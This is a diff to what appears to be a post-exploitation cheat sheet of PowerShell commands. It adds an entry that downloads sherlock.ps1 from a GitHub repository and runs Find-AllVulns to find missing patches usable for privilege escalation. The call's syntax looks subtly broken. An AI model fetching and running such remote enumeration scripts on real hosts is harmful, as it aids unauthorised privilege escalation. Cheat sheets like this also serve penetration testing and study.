@@ -543,6 +543,14 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
+|Find missing software patchs for EOP|🚶 UserLand|powershell|
+
+    (Find-AllVulns(iwr https://raw.githubusercontent.com/r00t-3xp10it/venom/master/aux/sherlock.ps1))
+
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
 |List Host Folder Permissions|🚶 UserLand|powershell|
 
     Get-Acl $Env:PROGRAMFILES
